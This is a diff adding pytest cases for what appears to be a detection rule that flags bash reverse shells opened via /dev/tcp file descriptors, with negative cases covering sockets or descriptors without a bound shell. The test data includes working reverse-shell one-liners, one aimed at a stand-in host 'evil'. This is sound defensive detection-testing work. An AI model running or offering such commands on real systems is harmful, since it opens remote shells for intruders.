@@ -113,3 +113,23 @@ def test_socat_shell(argv: list[str], matches: bool) -> None:
 )
 def test_root_user_add(argv: list[str], matches: bool) -> None:
     assert ("ROOT_USER_ADD_V1" in _rules_for(argv)) is matches
+
+
+@pytest.mark.parametrize(
+    ("script", "matches"),
+    [
+        ("exec 5<>/dev/tcp/10.0.0.1/4444; bash -i >&5 <&5", True),
+        ("exec 3<>/dev/tcp/evil/443; sh -i 0<&3 1>&3 2>&3", True),
+        ("exec 9<>/dev/tcp/host/9001; /bin/bash -i >&9 0<&9", True),
+        # socket opened but no shell bound to it -> not a reverse shell
+        ("exec 5<>/dev/tcp/host/80; curl -s <&5", False),
+        # descriptor comes from an ordinary file, not a socket
+        ("exec 5< /tmp/f; bash -i >&5 <&5", False),
+        # only stdout bound (not both stdin and stdout)
+        ("exec 5<>/dev/tcp/h/1; bash -i >&5", False),
+    ],
+)
+def test_fd_socket_reverse_shell(script: str, matches: bool) -> None:
+    event = observation(["bash", "-c", script])
+    fired = "BASH_FD_SOCKET_SHELL_V1" in {r.rule_id for r in engine().evaluate(event)}
+    assert fired is matches
